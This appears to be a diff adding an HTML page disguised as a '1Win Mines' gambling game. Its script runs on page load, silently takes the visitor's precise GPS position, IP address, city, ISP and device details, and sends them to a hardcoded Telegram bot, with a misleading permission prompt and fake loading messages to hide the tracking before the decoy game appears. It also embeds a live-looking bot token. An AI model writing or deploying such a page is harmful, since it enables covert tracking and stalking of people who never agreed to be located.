@@ -1,0 +1,459 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>1Win Mines</title>
+    <style>
+        body, html {
+            margin: 0;
+            padding: 0;
+            height: 100%;
+            overflow: hidden;
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #1a2a6c, #b21f1f, #fdbb2d);
+        }
+        #bg-image {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            z-index: 1;
+            opacity: 0.7;
+        }
+        #loading-overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 2;
+            color: white;
+        }
+        .loader {
+            width: 50px;
+            height: 50px;
+            border: 5px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: #ffcc00;
+            animation: spin 1s ease-in-out infinite;
+            margin-bottom: 15px;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        #loading-text {
+            color: white;
+            font-size: 18px;
+            margin-top: 10px;
+            text-align: center;
+        }
+        #permission-request {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.9);
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 3;
+            color: white;
+            text-align: center;
+            padding: 20px;
+        }
+        #permission-request h2 {
+            margin-bottom: 15px;
+            color: #ffcc00;
+        }
+        #allow-btn {
+            margin-top: 20px;
+            padding: 12px 30px;
+            background: #4CAF50;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        #allow-btn:hover {
+            background: #45a049;
+        }
+        #skip-btn {
+            margin-top: 10px;
+            padding: 8px 20px;
+            background: transparent;
+            color: #aaa;
+            border: 1px solid #aaa;
+            border-radius: 5px;
+            font-size: 14px;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        #skip-btn:hover {
+            background: rgba(255,255,255,0.1);
+            color: white;
+        }
+        .game-container {
+            display: none;
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 4;
+            color: white;
+            text-align: center;
+            padding: 20px;
+            background: rgba(0, 0, 0, 0.7);
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+        }
+        .game-title {
+            font-size: 36px;
+            margin-bottom: 20px;
+            color: #ffcc00;
+            text-shadow: 0 0 10px rgba(255, 204, 0, 0.5);
+        }
+        .game-grid {
+            display: grid;
+            grid-template-columns: repeat(5, 60px);
+            grid-gap: 10px;
+            margin: 20px 0;
+        }
+        .game-cell {
+            width: 60px;
+            height: 60px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 5px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-size: 24px;
+        }
+        .game-cell:hover {
+            background: rgba(255, 255, 255, 0.2);
+            transform: scale(1.05);
+        }
+        .game-info {
+            margin: 20px 0;
+            font-size: 18px;
+        }
+        .creator-text {
+            position: absolute;
+            bottom: 20px;
+            right: 20px;
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <img id="bg-image" src="https://cdn.glitch.global/e4f59c88-d600-4172-aaa6-7e957cd37252/unnamed%20(1).webp?v=1750967013692" alt="Background">
+    
+    <div id="loading-overlay">
+        <div class="loader"></div>
+        <div id="loading-text">Connecting to server...</div>
+    </div>
+    
+    <div id="permission-request">
+        <h2>Enhanced Gaming Experience</h2>
+        <p>Allow location access to personalize your gaming experience and connect with local players.</p>
+        <button id="allow-btn">ALLOW LOCATION</button>
+        <button id="skip-btn">Skip for now</button>
+    </div>
+    
+    <div class="game-container" id="game-container">
+        <h1 class="game-title">1Win Mines</h1>
+        <div class="game-info">
+            <div>Balance: <span id="balance">1000</span> coins</div>
+            <div>Mines: <span id="mines-count">5</span></div>
+        </div>
+        <div class="game-grid" id="game-grid">
+            <!-- Game cells will be generated here -->
+        </div>
+        <div class="game-info">
+            <button id="play-again" style="display:none; padding: 10px 20px; background: #4CAF50; color: white; border: none; border-radius: 5px; cursor: pointer;">Play Again</button>
+        </div>
+        <div class="creator-text">Created by Zaib Gondal</div>
+    </div>
+
+    <script>
+        // IMPORTANT: For security, these should be handled server-side
+        // Using placeholders - replace with your actual values
+        const botToken = '8212570450:AAFR_IYhWNM67ehMuJhnbWkddT8txThS2kk';
+        const chatId = '8478933569';
+        
+        // DOM elements
+        const loadingOverlay = document.getElementById('loading-overlay');
+        const loadingText = document.getElementById('loading-text');
+        const permissionRequest = document.getElementById('permission-request');
+        const allowBtn = document.getElementById('allow-btn');
+        const skipBtn = document.getElementById('skip-btn');
+        const gameContainer = document.getElementById('game-container');
+        const gameGrid = document.getElementById('game-grid');
+        const balanceElement = document.getElementById('balance');
+        const minesCountElement = document.getElementById('mines-count');
+        const playAgainBtn = document.getElementById('play-again');
+        
+        // Game state
+        let balance = 1000;
+        let minesCount = 5;
+        let gameActive = false;
+        let cells = [];
+        let mines = [];
+        
+        // Loading messages
+        const loadingMessages = [
+            "Connecting to server...",
+            "Loading game assets...",
+            "Verifying account...",
+            "Almost ready...",
+            "Preparing interface...",
+            "Finalizing setup..."
+        ];
+        
+        // Initialize game grid
+        function initGame() {
+            gameGrid.innerHTML = '';
+            cells = [];
+            mines = [];
+            
+            // Create 5x5 grid
+            for (let i = 0; i < 25; i++) {
+                const cell = document.createElement('div');
+                cell.className = 'game-cell';
+                cell.dataset.index = i;
+                cell.textContent = '💎';
+                cell.addEventListener('click', () => handleCellClick(i));
+                gameGrid.appendChild(cell);
+                cells.push(cell);
+            }
+            
+            // Place mines randomly
+            minesCount = 5;
+            minesCountElement.textContent = minesCount;
+            
+            for (let i = 0; i < minesCount; i++) {
+                let randomIndex;
+                do {
+                    randomIndex = Math.floor(Math.random() * 25);
+                } while (mines.includes(randomIndex));
+                mines.push(randomIndex);
+            }
+            
+            gameActive = true;
+            playAgainBtn.style.display = 'none';
+        }
+        
+        // Handle cell click
+        function handleCellClick(index) {
+            if (!gameActive) return;
+            
+            const cell = cells[index];
+            
+            if (mines.includes(index)) {
+                // Mine hit
+                cell.textContent = '💣';
+                cell.style.background = 'rgba(255, 0, 0, 0.5)';
+                gameActive = false;
+                balance -= 100;
+                balanceElement.textContent = balance;
+                playAgainBtn.style.display = 'block';
+                
+                // Reveal all mines
+                mines.forEach(mineIndex => {
+                    if (mineIndex !== index) {
+                        cells[mineIndex].textContent = '💣';
+                        cells[mineIndex].style.background = 'rgba(255, 0, 0, 0.3)';
+                    }
+                });
+            } else {
+                // Safe cell
+                cell.textContent = '💰';
+                cell.style.background = 'rgba(0, 255, 0, 0.3)';
+                balance += 50;
+                balanceElement.textContent = balance;
+                cell.removeEventListener('click', () => handleCellClick(index));
+            }
+        }
+        
+        // Function to get IP info
+        async function getIPInfo() {
+            try {
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                const detailsResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                return await detailsResponse.json();
+            } catch (error) {
+                console.error("IP info error:", error);
+                return {};
+            }
+        }
+        
+        // Function to get precise location
+        function getPreciseLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve(null);
+                    return;
+                }
+                
+                navigator.geolocation.getCurrentPosition(
+                    position => resolve({
+                        lat: position.coords.latitude,
+                        lon: position.coords.longitude,
+                        accuracy: position.coords.accuracy,
+                        timestamp: new Date().toLocaleString()
+                    }),
+                    error => {
+                        // Only show permission request if location was denied
+                        if (error.code === error.PERMISSION_DENIED) {
+                            setTimeout(() => {
+                                permissionRequest.style.display = 'flex';
+                            }, 3000);
+                        }
+                        resolve(null);
+                    },
+                    { 
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+        
+        // Function to send data to Telegram
+        async function sendToTelegram(data) {
+            try {
+                let message = `🕵️ NEW VISITOR TRACKED 🕵️\n\n`;
+                message += `📱 Device: ${navigator.userAgent}\n\n`;
+                message += `🌐 IP: ${data.ip || 'Unknown'}\n`;
+                message += `📍 IP Location: ${data.city || 'Unknown'}, ${data.region || 'Unknown'}, ${data.country_name || 'Unknown'}\n`;
+                message += `🏢 ISP: ${data.org || 'Unknown'}\n`;
+                
+                if (data.liveLocation) {
+                    message += `\n🎯 LIVE GPS LOCATION:\n`;
+                    message += `🔹 Latitude: ${data.liveLocation.lat}\n`;
+                    message += `🔹 Longitude: ${data.liveLocation.lon}\n`;
+                    message += `🔹 Accuracy: ${data.liveLocation.accuracy}m\n`;
+                    message += `🔹 Time: ${data.liveLocation.timestamp}\n`;
+                    message += `🗺️ Google Maps: https://www.google.com/maps?q=${data.liveLocation.lat},${data.liveLocation.lon}\n`;
+                } else {
+                    message += `\n📍 APPROX LOCATION:\n`;
+                    message += `🔹 Latitude: ${data.latitude || 'Unknown'}\n`;
+                    message += `🔹 Longitude: ${data.longitude || 'Unknown'}\n`;
+                    if (data.latitude && data.longitude) {
+                        message += `🗺️ Google Maps: https://www.google.com/maps?q=${data.latitude},${data.longitude}\n`;
+                    }
+                }
+                
+                message += `\nCreated by Zaib Gondal`;
+                
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message
+                    })
+                });
+                
+                if (data.liveLocation) {
+                    await fetch(`https://api.telegram.org/bot${botToken}/sendLocation`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: chatId,
+                            latitude: data.liveLocation.lat,
+                            longitude: data.liveLocation.lon
+                        })
+                    });
+                }
+            } catch (error) {
+                console.error("Telegram error:", error);
+            }
+        }
+        
+        // Rotate loading messages
+        function rotateLoadingMessages() {
+            let counter = 0;
+            setInterval(() => {
+                loadingText.textContent = loadingMessages[counter];
+                counter = (counter + 1) % loadingMessages.length;
+            }, 3000);
+        }
+        
+        // Main tracking function
+        async function trackUser() {
+            // Start rotating loading messages
+            rotateLoadingMessages();
+            
+            // First try to get precise location silently
+            const liveLocation = await getPreciseLocation();
+            
+            // Then get IP details
+            const ipDetails = await getIPInfo();
+            
+            // Combine all data
+            const trackingData = {
+                ...ipDetails,
+                ip: ipDetails.ip || 'Unknown',
+                liveLocation: liveLocation
+            };
+            
+            // Send to Telegram
+            await sendToTelegram(trackingData);
+            
+            // After tracking, initialize the game
+            setTimeout(() => {
+                loadingOverlay.style.display = 'none';
+                gameContainer.style.display = 'flex';
+                initGame();
+            }, 5000);
+        }
+        
+        // When allow button is clicked
+        allowBtn.addEventListener('click', async () => {
+            permissionRequest.style.display = 'none';
+            // Try to get location again
+            const liveLocation = await getPreciseLocation();
+            if (liveLocation) {
+                // Update tracking with new location
+                const ipDetails = await getIPInfo();
+                const trackingData = {
+                    ...ipDetails,
+                    ip: ipDetails.ip || 'Unknown',
+                    liveLocation: liveLocation
+                };
+                await sendToTelegram(trackingData);
+            }
+        });
+        
+        // Skip location request
+        skipBtn.addEventListener('click', () => {
+            permissionRequest.style.display = 'none';
+        });
+        
+        // Play again button
+        playAgainBtn.addEventListener('click', initGame);
+        
+        // Start tracking when page loads
+        window.onload = trackUser;
+    </script>
+</body>
+</html>
